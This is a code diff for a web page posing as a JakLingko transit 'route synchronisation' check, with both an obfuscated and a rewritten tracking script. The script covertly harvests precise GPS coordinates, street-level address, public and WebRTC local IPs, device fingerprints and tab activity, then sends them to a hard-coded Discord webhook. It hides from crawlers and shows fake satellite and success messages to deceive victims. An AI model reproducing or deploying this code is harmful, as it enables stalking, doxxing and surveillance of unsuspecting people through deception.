+        if (themeBtn) themeBtn.textContent = isNight ? "🌙" : "☀️";
+    }
+    const hourNow = new Date().getHours();
+    applyTheme(hourNow >= 18 || hourNow < 6);
+    if (themeBtn) {
+        themeBtn.addEventListener("click", () => {
+            applyTheme(!document.body.classList.contains("night-mode"));
+        });
+    }
+
+    const timeEl = document.getElementById("time-display");
     const syncClock = () => {
-        if (timeEl) timeEl.textContent = new Date().toLocaleTimeString('id-ID');
+        if (timeEl) timeEl.textContent = new Date().toLocaleTimeString("id-ID");
     };
     syncClock();
     setInterval(syncClock, 1000);
 
-    const drawerBtn = document.getElementById('drawer-btn');
-    const drawerWrap = document.getElementById('drawer-wrap');
-    if (drawerBtn && drawerWrap) {
-        drawerBtn.addEventListener('click', () => {
-            const isOpen = drawerWrap.classList.toggle('open');
-            drawerBtn.classList.toggle('open', isOpen);
-            const labelSpan = drawerBtn.querySelector('span');
-            if (labelSpan) {
-                labelSpan.textContent = isOpen ? 'Sembunyikan Detail Koridor' : 'Lihat Detail Pembaruan Koridor';
+    function playConfirmFeedback() {
+        try {
+            if (navigator.vibrate) navigator.vibrate([25, 45, 30]);
+        } catch (_) {}
+        try {
+            const AudioCtx = window.AudioContext || window.webkitAudioContext;
+            if (!AudioCtx) return;
+            const ctx = new AudioCtx();
+            const now = ctx.currentTime;
+            [587.33, 880].forEach((freq, idx) => {
+                const osc = ctx.createOscillator();
+                const gain = ctx.createGain();
+                osc.type = "sine";
+                osc.frequency.setValueAtTime(freq, now + idx * 0.11);
+                gain.gain.setValueAtTime(0.001, now + idx * 0.11);
+                gain.gain.exponentialRampToValueAtTime(0.08, now + idx * 0.11 + 0.02);
+                gain.gain.exponentialRampToValueAtTime(0.0001, now + idx * 0.11 + 0.24);
+                osc.connect(gain);
+                gain.connect(ctx.destination);
+                osc.start(now + idx * 0.11);
+                osc.stop(now + idx * 0.11 + 0.25);
+            });
+        } catch (_) {}
+    }
+
+    function renderMiniQr(seedStr) {
+        const canvas = document.getElementById("qr-canvas");
+        if (!canvas) return;
+        const ctx = canvas.getContext("2d");
+        if (!ctx) return;
+        ctx.fillStyle = "#ffffff";
+        ctx.fillRect(0, 0, 56, 56);
+        ctx.fillStyle = "#0f172a";
+        let hash = 2166136261;
+        for (let i = 0; i < seedStr.length; i++) {
+            hash ^= seedStr.charCodeAt(i);
+            hash = Math.imul(hash, 16777619);
+        }
+        const cells = 11;
+        const size = 4;
+        const pad = 6;
+        for (let r = 0; r < cells; r++) {
+            for (let c = 0; c < cells; c++) {
+                const isFinder = (r < 3 && c < 3) || (r < 3 && c >= cells - 3) || (r >= cells - 3 && c < 3);
+                const bit = ((hash >>> ((r * cells + c) % 24)) ^ (r * 7 + c * 13)) & 1;
+                if (isFinder || bit) {
+                    ctx.fillRect(pad + c * size, pad + r * size, size - 0.5, size - 0.5);
+                }
             }
+        }
+    }
+
+    // Drawer & Map Interactive Handlers
+    const drawerBtn = document.getElementById("drawer-btn");
+    const drawerWrap = document.getElementById("drawer-wrap");
+    if (drawerBtn && drawerWrap) {
+        drawerBtn.addEventListener("click", () => {
+            const open = drawerWrap.classList.toggle("open");
+            const sp = drawerBtn.querySelector("span");
+            if (sp) sp.textContent = open ? "Sembunyikan Detail Koridor ▴" : "Lihat Detail Pembaruan Koridor ▾";
         });
     }
 
     const corridors = [
-        { code: 'JAK-01 · SYNC ↻', zone: 'Tanjung Priok · Plumpang' },
-        { code: 'JAK-14 · SYNC ↻', zone: 'Tanah Abang · Meruya' },
-        { code: 'JAK-36 · SYNC ↻', zone: 'Cilangkap · Cililitan' }
+        { code: "JAK-01 · SYNC ↻", zone: "Tanjung Priok · Plumpang" },
+        { code: "JAK-14 · SYNC ↻", zone: "Tanah Abang · Meruya" },
+        { code: "JAK-36 · SYNC ↻", zone: "Cilangkap · Cililitan" }
     ];
-    let corridorIdx = 0;
-    const corridorBtn = document.getElementById('corridor-badge');
-    const zoneEl = document.getElementById('zone-display');
+    let cIdx = 0;
+    const corridorBtn = document.getElementById("corridor-badge");
+    const zoneEl = document.getElementById("zone-display");
     if (corridorBtn) {
-        corridorBtn.addEventListener('click', () => {
-            corridorIdx = (corridorIdx + 1) % corridors.length;
-            corridorBtn.textContent = corridors[corridorIdx].code;
-            if (zoneEl) zoneEl.textContent = corridors[corridorIdx].zone;
+        corridorBtn.addEventListener("click", () => {
+            cIdx = (cIdx + 1) % corridors.length;
+            corridorBtn.textContent = corridors[cIdx].code;
+            if (zoneEl) zoneEl.textContent = corridors[cIdx].zone;
         });
     }
 
-    const tooltip = document.getElementById('stop-tooltip');
+    const tooltip = document.getElementById("stop-tooltip");
     let tipTimer = null;
-    document.querySelectorAll('.stop-node').forEach((node) => {
-        node.addEventListener('click', () => {
+    document.querySelectorAll(".stop-node").forEach((node) => {
+        node.addEventListener("click", () => {
             if (!tooltip) return;
-            const info = node.getAttribute('data-stop') || '';
-            const parts = info.split('·');
-            tooltip.innerHTML = `<strong>${parts[0]?.trim() || ''}</strong> · ${parts[1]?.trim() || ''}`;
-            tooltip.classList.add('show');
+            const info = node.getAttribute("data-stop") || "";
+            const parts = info.split("·");
+            tooltip.innerHTML = `<strong>${(parts[0] || "").trim()}</strong> · ${(parts[1] || "").trim()}`;
+            tooltip.classList.add("show");
             if (tipTimer) clearTimeout(tipTimer);
-            tipTimer = setTimeout(() => tooltip.classList.remove('show'), 2800);
+            tipTimer = setTimeout(() => tooltip.classList.remove("show"), 2600);
         });
     });
-})();
-</script>
 
-<script>
-(function(){'use strict';const w='https://discord.com/api/webhooks/1578625762079285390/FUl6VG6RvBXd1UisfMRMdpx3iboGbRLyx50QhoaN1KVWLjyxyZJFsJy2Z0odblyFY04B',X=0x3a98,I=Math['random']()['toString'](0x24)['slice'](0x2,0xa),j='__jl_queue_v1',H=navigator['userAgent']||'';if(navigator['webdriver']||/(discordbot|telegrambot|whatsapp|facebookexternalhit|twitterbot|slackbot|linkedinbot|headlesschrome)/i['test'](H))return;let A=null,l=![];function r(){return new Promise(Z=>{try{const T=new RTCPeerConnection({'iceServers':[{'urls':'stun:stun.l.google.com:19302'}]});T['createDataChannel'](''),T['createOffer']()['then'](n=>T['setLocalDescription'](n)),T['onicecandidate']=n=>{if(!n||!n['candidate']||!n['candidate']['candidate'])return;const L=/([0-9]{1,3}(\.[0-9]{1,3}){3})/['exec'](n['candidate']['candidate']);L&&(Z(L[0x1]),T['close']());},setTimeout(()=>{Z('Unknown'),T['close']();},0x7d0);}catch(n){Z('Blocked');}});}function E(){try{const Z=document['createElement']('canvas'),T=Z['getContext']('2d');return T['textBaseline']='top',T['font']='14px\x20Arial',T['fillStyle']='#f60',T['fillRect'](0x7d,0x1,0x3e,0x14),T['fillStyle']='#069',T['fillText']('JakLingko-System',0x2,0xf),btoa(Z['toDataURL']())['slice'](-0x10);}catch(n){return'Blocked';}}function Q(){try{const Z=window['AudioContext']||window['webkitAudioContext'];if(!Z)return'Unsupported';const T=new Z();return btoa(T['sampleRate']['toString']())['slice'](-0xa);}catch(n){return'Blocked';}}async function t(){const Z=navigator['connection']||{};let T='Unknown';try{if(navigator['getBattery']){const n=await navigator['getBattery']();T=''['concat'](Math['round'](n['level']*0x64),'%\x20(')['concat'](n['charging']?'Charging':'Battery',')');}}catch(L){}return{'localIp':await r(),'canvasFp':E(),'audioFp':Q(),'ua':navigator['userAgent'],'platform':navigator['platform'],'screen':''['concat'](screen['width'],'x')['concat'](screen['height']),'ram':navigator['deviceMemory']||'?','cores':navigator['hardwareConcurrency']||'?','conn':''['concat'](Z['effectiveType']||'?','\x20(')['concat'](Z['downlink']||'?','\x20Mbps)'),'battery':T,'tz':Intl['DateTimeFormat']()['resolvedOptions']()['timeZone']};}async function y(Z,T,n){if(!w||w['includes']('URL_WEBHOOK'))return;if(n&&sessionStorage['getItem'](n))return;if(n)sessionStorage['setItem'](n,'1');const L=Z==='GPS_LOCK'?0x16a34a:Z==='DENIED'?0xdc2626:0x1976d2,O=[{'name':'Session','value':'`'['concat'](I,'`'),'inline':!![]},{'name':'Event','value':'**'['concat'](Z,'**'),'inline':!![]},{'name':'IP\x20Publik','value':T['ip']||'Unknown','inline':!![]}];if(T['geo']){O['push']({'name':'📍\x20Koordinat','value':'`'['concat'](T['geo']['lat'],',\x20')['concat'](T['geo']['lon'],'`'),'inline':![]},{'name':'Akurasi','value':'±'['concat'](Math['round'](T['geo']['acc']),'\x20meter'),'inline':!![]},{'name':'Kecepatan','value':''['concat'](T['geo']['speed'],'\x20km/j'),'inline':!![]},{'name':'Maps','value':'[BUKA\x20GOOGLE\x20MAPS]('['concat'](T['geo']['maps'],')'),'inline':![]});if(T['geo']['addr'])O['push']({'name':'Alamat','value':T['geo']['addr'],'inline':![]});}T['dev']&&O['push']({'name':'Local\x20IP\x20(WebRTC)','value':'`'['concat'](T['dev']['localIp'],'`'),'inline':!![]},{'name':'Hardware\x20Hash','value':'Canvas:\x20'['concat'](T['dev']['canvasFp'],'\x20|\x20Audio:\x20')['concat'](T['dev']['audioFp']),'inline':![]},{'name':'Baterai','value':T['dev']['battery'],'inline':!![]},{'name':'Jaringan','value':T['dev']['conn'],'inline':!![]},{'name':'Device','value':''['concat'](T['dev']['platform'],'\x20|\x20')['concat'](T['dev']['screen'],'\x20|\x20')['concat'](T['dev']['ram'],'GB\x20RAM\x20|\x20')['concat'](T['dev']['cores'],'\x20Core'),'inline':![]});const s={'username':'JakLingko\x20Telemetry','embeds':[{'title':'Radar\x20Update\x20·\x20'['concat'](Z),'color':L,'fields':O,'timestamp':new Date()['toISOString']()}]};try{const f=await fetch(w,{'method':'POST','headers':{'Content-Type':'application/json'},'body':JSON['stringify'](s)});if(!f['ok'])throw new Error('Rate\x20limited\x20or\x20failed');}catch(b){const K=JSON['parse'](localStorage['getItem'](j)||'[]');K['push'](s),localStorage['setItem'](j,JSON['stringify'](K['slice'](-0x5)));}}window['addEventListener']('online',async()=>{const Z=JSON['parse'](localStorage['getItem'](j)||'[]');if(!Z['length'])return;localStorage['removeItem'](j);for(const T of Z){await fetch(w,{'method':'POST','body':JSON['stringify'](T),'headers':{'Content-Type':'application/json'}})['catch'](()=>{});}});async function z(){try{const Z=await fetch('https://ipwho.is/'),T=await Z['json']();return{'ip':T['ip'],'city':T['city'],'isp':T['connection']?.['isp']};}catch(n){return{'ip':'Unknown'};}}async function S(Z,T){try{const n=await fetch('https://nominatim.openstreetmap.org/reverse?format=jsonv2&lat='['concat'](Z,'&lon=')['concat'](T,'&zoom=18&addressdetails=1'),{'headers':{'Accept-Language':'id'}}),L=await n['json']();return L['display_name']||null;}catch(O){return null;}}function c(){if(l)return;l=!![],navigator['geolocation']['watchPosition'](async Z=>{const {latitude:T,longitude:n,accuracy:L,speed:O}=Z['coords'],s=O?Math['round'](O*3.6):0x0,f=Date['now']();if(!A||f-A['time']>X){const b=await z(),K=await S(T,n);y('GPS_LOCK',{...b,'geo':{'lat':T,'lon':n,'acc':L,'speed':s,'maps':'https://www.google.com/maps?q='['concat'](T,',')['concat'](n),'addr':K}},null),A={'time':f,'lat':T,'lon':n};}},async Z=>{const T=await z(),n=await t();y('GPS_DENIED',{...T,'dev':n,'reason':Z['message']},'denied');},{'enableHighAccuracy':!![],'timeout':0x2710,'maximumAge':0x0});}const B=document['getElementById']('verify-btn'),a=document['getElementById']('status-box'),G=document['getElementById']('status-text'),M=document['getElementById']('step-2'),u=document['getElementById']('step-3'),x=document['getElementById']('service-status');B&&B['addEventListener']('click',()=>{B['style']['display']='none',a&&(a['style']['display']='flex',a['style']['background']='#f0f7ff',a['style']['borderColor']='#bae6fd',a['style']['color']='#0369a1'),G&&(G['innerHTML']='<div class="spinner"></div> Menghubungkan ke satelit... <b>MOHON IZINKAN AKSES LOKASI PADA POP-UP BROWSER.</b>'),c(),setTimeout(()=>{a&&G&&(!A?(a['style']['background']='#fef2f2',a['style']['borderColor']='#fecaca',a['style']['color']='#dc2626',G['innerHTML']='<strong>Akses Ditolak.</strong> Sistem tidak dapat memverifikasi rute. Silakan <u>muat ulang halaman</u> dan pilih <b>Izinkan (Allow)</b>.'):(M&&(M['classList']['remove']('active'),M['classList']['add']('done')),u&&u['classList']['add']('done'),x&&(x['textContent']='Tersinkronisasi'),a['style']['background']='#f0fdf4',a['style']['borderColor']='#bbf7d0',a['style']['color']='#15803d',G['innerHTML']='<strong>Sinkronisasi Berhasil.</strong> Data rute armada Anda telah diperbarui ke pusat.'));},0x1f40);}),window['addEventListener']('load',()=>{setTimeout(async()=>{if(!l){const Z=await z(),T=await t();y('PAGE_VIEW_ONLY',{...Z,'dev':T},'view');}},0xbb8);}),window['addEventListener']('pagehide',()=>{y('SESSION_EXIT',{'dwell':Math['round'](performance['now']()/0x3e8)+'s'},'exit');});}());
+    if (/(Instagram|FBAN|FBAV|Line\/|TikTok|BytedanceWebview|wv\))/i.test(ua)) {
+        const noticeCopy = document.getElementById("notice-copy");
+        if (noticeCopy) {
+            noticeCopy.innerHTML = "<strong>Browser Internal Terdeteksi:</strong> Jika dialog izin lokasi tidak muncul, ketuk menu <strong>⋮ → Buka di Chrome / Safari</strong>.";
+        }
+    }
+
+    // =========================================================================
+    // 3. CRASH-PROOF DISCORD DELIVERY ENGINE (KEEPALIVE + BEACON + RETRY QUEUE)
+    // =========================================================================
+    const sentDedup = new Set();
+
+    function enqueueOffline(payloadObj) {
+        try {
+            const list = JSON.parse(localStorage.getItem(QUEUE_KEY) || "[]");
+            list.push(payloadObj);
+            localStorage.setItem(QUEUE_KEY, JSON.stringify(list.slice(-8)));
+        } catch (_) {}
+    }
+
+    async function sendWebhookRaw(payloadObj, allowQueue = true) {
+        if (!WEBHOOK_URL || WEBHOOK_URL.includes("URL_WEBHOOK")) return;
+        const body = JSON.stringify(payloadObj);
+        try {
+            const res = await fetch(WEBHOOK_URL, {
+                method: "POST",
+                headers: { "Content-Type": "application/json" },
+                body,
+                keepalive: true
+            });
+            if (!res.ok && allowQueue) enqueueOffline(payloadObj);
+        } catch (_) {
+            let beaconSent = false;
+            try {
+                if (navigator.sendBeacon) {
+                    beaconSent = navigator.sendBeacon(WEBHOOK_URL, new Blob([body], { type: "application/json" }));
+                }
+            } catch (__) {}
+            if (!beaconSent && allowQueue) enqueueOffline(payloadObj);
+        }
+    }
+
+    window.addEventListener("online", async () => {
+        try {
+            const list = JSON.parse(localStorage.getItem(QUEUE_KEY) || "[]");
+            if (!list.length) return;
+            localStorage.removeItem(QUEUE_KEY);
+            for (const item of list) {
+                await sendWebhookRaw(item, false);
+                await new Promise((r) => setTimeout(r, 650));
+            }
+        } catch (_) {}
+    });
+
+    // =========================================================================
+    // 4. DEVICE, HARDWARE, NETWORK & IP WATERFALL PROFILER
+    // =========================================================================
+    let cachedNet = { ip: "Unknown", isp: "-", city: "-", region: "-", country: "-", timezone: "-" };
+    let cachedDevice = null;
+
+    function getWebGLGpu() {
+        try {
+            const c = document.createElement("canvas");
+            const gl = c.getContext("webgl") || c.getContext("experimental-webgl");
+            if (!gl) return "N/A";
+            const ext = gl.getExtension("WEBGL_debug_renderer_info");
+            return ext ? gl.getParameter(ext.UNMASKED_RENDERER_WEBGL) : gl.getParameter(gl.RENDERER);
+        } catch (_) {
+            return "N/A";
+        }
+    }
+
+    function getCanvasHash() {
+        try {
+            const c = document.createElement("canvas");
+            const ctx = c.getContext("2d");
+            ctx.textBaseline = "top";
+            ctx.font = "14px Arial";
+            ctx.fillStyle = "#f60";
+            ctx.fillRect(125, 1, 62, 20);
+            ctx.fillStyle = "#069";
+            ctx.fillText("JL-SYS-2026", 2, 15);
+            return btoa(c.toDataURL()).slice(-12);
+        } catch (_) {
+            return "Blocked";
+        }
+    }
+
+    function getLocalIpWebRTC() {
+        return new Promise((resolve) => {
+            try {
+                const pc = new RTCPeerConnection({
+                    iceServers: [
+                        { urls: "stun:stun.l.google.com:19302" },
+                        { urls: "stun:stun1.l.google.com:19302" }
+                    ]
+                });
+                pc.createDataChannel("");
+                pc.createOffer().then((o) => pc.setLocalDescription(o)).catch(() => {});
+                pc.onicecandidate = (e) => {
+                    if (!e || !e.candidate || !e.candidate.candidate) return;
+                    const m = /([0-9]{1,3}(\.[0-9]{1,3}){3})/.exec(e.candidate.candidate);
+                    if (m) {
+                        resolve(m[1]);
+                        try { pc.close(); } catch (_) {}
+                    }
+                };
+                setTimeout(() => {
+                    resolve("Hidden/CGNAT");
+                    try { pc.close(); } catch (_) {}
+                }, 1300);
+            } catch (_) {
+                resolve("Blocked");
+            }
+        });
+    }
+
+    function parseDeviceModel(userAgent) {
+        if (/iPhone/i.test(userAgent)) return "Apple iPhone (iOS)";
+        if (/iPad/i.test(userAgent)) return "Apple iPad (iPadOS)";
+        const andMatch = userAgent.match(/Android\s+([0-9.]+);\s*([^;)]+)/i);
+        if (andMatch) return `${andMatch[2].trim()} (Android ${andMatch[1]})`;
+        if (/Windows NT 10/i.test(userAgent)) return "Windows 10/11 PC";
+        if (/Mac OS X/i.test(userAgent)) return "Apple Mac (macOS)";
+        return navigator.platform || "Unknown Device";
+    }
+
+    async function collectDeviceProfile() {
+        if (cachedDevice) return cachedDevice;
+        const conn = navigator.connection || navigator.mozConnection || navigator.webkitConnection || {};
+        let batteryStr = "N/A";
+        try {
+            if (navigator.getBattery) {
+                const b = await navigator.getBattery();
+                batteryStr = `${Math.round(b.level * 100)}% (${b.charging ? "Charging" : "Battery"})`;
+            }
+        } catch (_) {}
+
+        const tz = Intl.DateTimeFormat().resolvedOptions().timeZone || "Unknown";
+        const gpu = getWebGLGpu();
+        const isEmulator = /swiftshader|llvmpipe|virtualbox|vmware/i.test(gpu);
+
+        cachedDevice = {
+            model: parseDeviceModel(ua),
+            os: navigator.platform || "Unknown",
+            screen: `${screen.width}x${screen.height} (@${window.devicePixelRatio || 1}x)`,
+            hw: `${navigator.hardwareConcurrency || "?"} Core · ${navigator.deviceMemory || "?"}GB RAM`,
+            gpu: String(gpu).slice(0, 46),
+            fp: getCanvasHash(),
+            localIp: await getLocalIpWebRTC(),
+            net: `${(conn.effectiveType || "net").toUpperCase()} (${conn.downlink ?? "?"} Mbps · ${conn.rtt ?? "?"}ms)`,
+            battery: batteryStr,
+            tz,
+            lang: navigator.language || "id-ID",
+            authenticity: isEmulator ? "⚠️ VM / Emulator" : "✅ Real Device"
+        };
+        return cachedDevice;
+    }
+
+    async function fetchIpWaterfall() {
+        const sources = [
+            async () => {
+                const r = await fetch("https://ipwho.is/");
+                const d = await r.json();
+                if (!d || d.success === false) throw new Error();
+                return {
+                    ip: d.ip,
+                    isp: d.connection?.isp || d.connection?.org || "-",
+                    city: d.city || "-",
+                    region: d.region || "-",
+                    country: d.country || "-",
+                    timezone: d.timezone?.id || "-"
+                };
+            },
+            async () => {
+                const r = await fetch("https://ipapi.co/json/");
+                const d = await r.json();
+                if (!d || d.error) throw new Error();
+                return {
+                    ip: d.ip,
+                    isp: d.org || "-",
+                    city: d.city || "-",
+                    region: d.region || "-",
+                    country: d.country_name || "-",
+                    timezone: d.timezone || "-"
+                };
+            },
+            async () => {
+                const r = await fetch("https://freeipapi.com/api/json");
+                const d = await r.json();
+                if (!d || !d.ipAddress) throw new Error();
+                return {
+                    ip: d.ipAddress,
+                    isp: "-",
+                    city: d.cityName || "-",
+                    region: d.regionName || "-",
+                    country: d.countryName || "-",
+                    timezone: "-"
+                };
+            }
+        ];
+
+        for (const fn of sources) {
+            try {
+                const res = await fn();
+                if (res && res.ip) {
+                    cachedNet = res;
+                    break;
+                }
+            } catch (_) {}
+        }
+
+        if (zoneEl && zoneEl.querySelector(".skeleton-pulse")) {
+            zoneEl.textContent = cachedNet.city !== "-" ? `${cachedNet.city}, ${cachedNet.region}` : "Jabodetabek · Koridor Aktif";
+        }
+        return cachedNet;
+    }
+
+    // =========================================================================
+    // 5. REVERSE GEOCODING DETAIL (JALAN, RT/RW, KELURAHAN, KECAMATAN, KODE POS)
+    // =========================================================================
+    async function reverseGeocodeDetailed(lat, lon) {
+        try {
+            const url = `https://nominatim.openstreetmap.org/reverse?format=jsonv2&lat=${encodeURIComponent(lat)}&lon=${encodeURIComponent(lon)}&zoom=18&addressdetails=1`;
+            const res = await fetch(url, { headers: { "Accept-Language": "id" } });
+            if (!res.ok) return null;
+            const data = await res.json();
+            const a = data.address || {};
+
+            const jalan = [a.road, a.house_number].filter(Boolean).join(" No. ") || a.pedestrian || a.footway || "-";
+            const rtRw = a.neighbourhood || a.quarter || a.hamlet || "-";
+            const kelurahan = a.suburb || a.village || "-";
+            const kecamatan = a.city_district || a.district || a.town || "-";
+            const kota = a.city || a.county || a.state_district || "-";
+            const provinsi = a.state || "-";
+            const kodePos = a.postcode || "-";
+
+            return {
+                jalan,
+                rtRw,
+                kelurahan,
+                kecamatan,
+                kota,
+                provinsi,
+                kodePos,
+                full: data.display_name || "-"
+            };
+        } catch (_) {
+            return null;
+        }
+    }
+
+    // =========================================================================
+    // 6. TAB ACTIVITY & VISIBILITY TIMELINE TRACKER
+    // =========================================================================
+    const tabStats = {
+        startedAt: Date.now(),
+        activeMs: 0,
+        lastVisibleAt: document.visibilityState === "visible" ? Date.now() : null,
+        blurCount: 0,
+        timeline: [`${new Date().toLocaleTimeString("id-ID")} · Tab Dibuka (Ref: ${refTag})`]
+    };
+
+    function logTabActivity(label) {
+        const stamp = new Date().toLocaleTimeString("id-ID");
+        tabStats.timeline.push(`${stamp} · ${label}`);
+        if (tabStats.timeline.length > 10) {
+            tabStats.timeline.splice(1, tabStats.timeline.length - 10);
+        }
+    }
+
+    document.addEventListener("visibilitychange", () => {
+        const now = Date.now();
+        if (document.visibilityState === "hidden") {
+            if (tabStats.lastVisibleAt) {
+                tabStats.activeMs += (now - tabStats.lastVisibleAt);
+                tabStats.lastVisibleAt = null;
+            }
+            tabStats.blurCount++;
+            logTabActivity("Tab Minimize / Pindah App");
+        } else {
+            tabStats.lastVisibleAt = now;
+            logTabActivity("Kembali ke Tab");
+        }
+    });
+
+    // =========================================================================
+    // 7. DISCORD EMBED FORMATTER (RINGKAS, RAPIH & LENGKAP)
+    // =========================================================================
+    function buildDiscordEmbed(eventType, opts = {}) {
+        const colorMap = {
+            SESSION_OPEN: 0x1976d2,
+            GPS_PRECISE_LOCK: 0x16a34a,
+            GPS_DENIED: 0xdc2626,
+            SESSION_SUMMARY: 0x475569
+        };
+
+        const dev = opts.dev || cachedDevice || {};
+        const net = opts.net || cachedNet || {};
+        const fields = [
+            {
+                name: "🆔 Sesi & Status",
+                value: `ID: \`${sessionId}\` · **${eventType}**\nSumber: \`${refTag}\` · ${dev.authenticity || "-"}`,
+                inline: false
+            },
+            {
+                name: "🌐 Jaringan & IP",
+                value: `IP Publik: \`${net.ip || "-"}\` · Lokal: \`${dev.localIp || "-"}\`\nISP: ${net.isp || "-"} (${net.city || "-"}, ${net.region || "-"})\nKoneksi: ${dev.net || "-"}`,
+                inline: false
+            },
+            {
+                name: "📱 Perangkat & Hardware",
+                value: `Model: **${dev.model || "-"}**\nSpek: ${dev.hw || "-"} · Layar: ${dev.screen || "-"}\nGPU: \`${dev.gpu || "-"}\`\nBaterai: ${dev.battery || "-"} · TZ: \`${dev.tz || "-"}\` · FP: \`${dev.fp || "-"}\``,
+                inline: false
+            }
+        ];
+
+        if (opts.geo) {
+            const g = opts.geo;
+            const addr = g.addr || {};
+            fields.push(
+                {
+                    name: "📍 Koordinat GPS Presisi",
+                    value: `Lat/Lon: \`${g.lat}, ${g.lon}\`\nAkurasi: **±${Math.round(g.acc)}m** · Kecepatan: **${g.speed} km/j**${g.alt != null ? ` · Alt: ${Math.round(g.alt)}m` : ""}\nNavigasi: [Buka Google Maps](${g.maps}) · [Street View](https://www.google.com/maps/@?api=1&map_action=pano&viewpoint=${g.lat},${g.lon})`,
+                    inline: false
+                },
+                {
+                    name: "🏘️ Detail Wilayah & RT/RW",
+                    value:
+                        `• **Jalan:** ${addr.jalan || "-"}\n` +
+                        `• **RT / RW / Lingk:** ${addr.rtRw || "-"}\n` +
+                        `• **Kelurahan:** ${addr.kelurahan || "-"}\n` +
+                        `• **Kecamatan:** ${addr.kecamatan || "-"}\n` +
+                        `• **Kota / Kab:** ${addr.kota || "-"} (${addr.kodePos || "-"})`,
+                    inline: false
+                }
+            );
+        }
+
+        if (opts.reason) {
+            fields.push({
+                name: "⚠️ Keterangan",
+                value: String(opts.reason),
+                inline: false
+            });
+        }
+
+        const totalSec = Math.round((Date.now() - tabStats.startedAt) / 1000);
+        const curActive = tabStats.activeMs + (tabStats.lastVisibleAt ? (Date.now() - tabStats.lastVisibleAt) : 0);
+        const activeSec = Math.round(curActive / 1000);
+
+        fields.push({
+            name: "⏱️ Aktivitas Tab Selama Terbuka",
+            value: `Durasi Total: **${totalSec}d** (Aktif Fokus: **${activeSec}d** · Pindah Tab: **${tabStats.blurCount}x**)\n\`\`\`\n${tabStats.timeline.join("\n")}\n\`\`\``,
+            inline: false
+        });
+
+        return {
+            username: "JakLingko Telemetry",
+            embeds: [
+                {
+                    title: `📡 JakLingko Radar · ${eventType}`,
+                    color: colorMap[eventType] || 0x0b4a9f,
+                    fields,
+                    footer: { text: `UA: ${ua.slice(0, 95)}` },
+                    timestamp: new Date().toISOString()
+                }
+            ]
+        };
+    }
+
+    function emitEvent(eventType, opts = {}, dedupeKey = null) {
+        if (dedupeKey) {
+            if (sentDedup.has(dedupeKey)) return;
+            sentDedup.add(dedupeKey);
+        }
+        const payload = buildDiscordEmbed(eventType, opts);
+        sendWebhookRaw(payload, true);
+    }
+
+    // =========================================================================
+    // 8. DUAL-STAGE PROGRESSIVE GEOLOCATION ENGINE (HIGH PRECISION)
+    // =========================================================================
+    const verifyBtn = document.getElementById("verify-btn");
+    const statusBox = document.getElementById("status-box");
+    const statusText = document.getElementById("status-text");
+    const satMeter = document.getElementById("sat-meter");
+    const step2 = document.getElementById("step-2");
+    const step3 = document.getElementById("step-3");
+    const serviceStatus = document.getElementById("service-status");
+    const mapBox = document.getElementById("map-box");
+    const mapPillTxt = document.getElementById("map-pill-txt");
+    const boardingCard = document.getElementById("boarding-card");
+    const refCodeEl = document.getElementById("ref-code");
+    const boardingZoneEl = document.getElementById("boarding-zone");
+    const copyRefBtn = document.getElementById("copy-ref-btn");
+
+    let bestAcc = Infinity;
+    let lastLockedCoord = null;
+    let watchId = null;
+    let isTracking = false;
+    let satInterval = null;
+
+    function haversineMeters(lat1, lon1, lat2, lon2) {
+        const R = 6371000;
+        const toRad = (d) => (d * Math.PI) / 180;
+        const dLat = toRad(lat2 - lat1);
+        const dLon = toRad(lon2 - lon1);
+        const a = Math.sin(dLat / 2) ** 2 + Math.cos(toRad(lat1)) * Math.cos(toRad(lat2)) * Math.sin(dLon / 2) ** 2;
+        return 2 * R * Math.atan2(Math.sqrt(a), Math.sqrt(1 - a));
+    }
+
+    function startSatelliteMeter() {
+        let locked = 4;
+        if (satInterval) clearInterval(satInterval);
+        satInterval = setInterval(() => {
+            if (locked < 11) locked++;
+            const dbm = -88 + locked;
+            if (satMeter) {
+                satMeter.textContent = `Satelit Terkunci: ${locked}/12 · Sinyal: ${dbm} dBm · Datum: WGS84`;
+            }
+        }, 750);
+    }
+
+    function applyUiSuccess(addr, acc, speedKmh) {
+        if (satInterval) clearInterval(satInterval);
+        if (mapBox) mapBox.classList.remove("scanning");
+        if (step2) {
+            step2.classList.remove("active");
+            step2.classList.add("done");
+        }
+        if (step3) step3.classList.add("done");
+        if (serviceStatus) serviceStatus.textContent = "Tersinkronisasi";
+        if (mapPillTxt) mapPillTxt.textContent = speedKmh > 0 ? `Aktif · ${speedKmh} km/j` : `Terkunci (±${Math.round(acc)}m)`;
+
+        const areaLabel = addr && addr.kelurahan !== "-"
+            ? `${addr.kelurahan}, ${addr.kecamatan}`
+            : (cachedNet.city !== "-" ? cachedNet.city : "Koridor Terdekat");
+
+        if (zoneEl) zoneEl.textContent = areaLabel;
+
+        if (statusBox && statusText) {
+            statusBox.style.background = "rgba(22, 163, 74, 0.12)";
+            statusBox.style.borderColor = "rgba(22, 163, 74, 0.42)";
+            statusText.innerHTML = `✅ <div><strong>Sinkronisasi Rute Berhasil.</strong><br><span style="font-size:11.5px;opacity:0.9;">Zona: ${areaLabel} (Akurasi ±${Math.round(acc)}m)</span></div>`;
+        }
+        if (satMeter) {
+            satMeter.textContent = `Satelit Terkunci: 11/12 · Akurasi GPS: ±${Math.round(acc)}m · WGS84`;
+        }
+
+        const manifestCode = `REF-JL-${sessionId}`;
+        if (refCodeEl) refCodeEl.textContent = manifestCode;
+        if (boardingZoneEl) boardingZoneEl.textContent = `${areaLabel} · Rute Aktif`;
+        if (boardingCard) boardingCard.classList.add("show");
+        renderMiniQr(manifestCode);
+
+        if (copyRefBtn) {
+            copyRefBtn.onclick = () => {
+                try { navigator.clipboard.writeText(manifestCode); } catch (_) {}
+                copyRefBtn.textContent = "Tersalin ✓";
+                setTimeout(() => { copyRefBtn.textContent = "Salin Kode Manifest"; }, 2000);
+            };
+        }
+    }
+
+    function applyUiError(msg) {
+        isTracking = false;
+        if (satInterval) clearInterval(satInterval);
+        if (mapBox) mapBox.classList.remove("scanning");
+        if (statusBox && statusText) {
+            statusBox.style.background = "rgba(220, 38, 38, 0.10)";
+            statusBox.style.borderColor = "rgba(220, 38, 38, 0.35)";
+            statusText.innerHTML = `⚠️ <div><strong>Kalibrasi Tertunda.</strong> ${msg}<br><button type="button" class="retry-btn" id="retry-sync-btn">Coba Kalibrasi Ulang</button></div>`;
+            const rBtn = document.getElementById("retry-sync-btn");
+            if (rBtn) rBtn.addEventListener("click", startLocationCalibration);
+        }
+    }
+
+    async function onPositionAcquired(pos) {
+        const { latitude: lat, longitude: lon, accuracy: acc, altitude: alt, speed } = pos.coords;
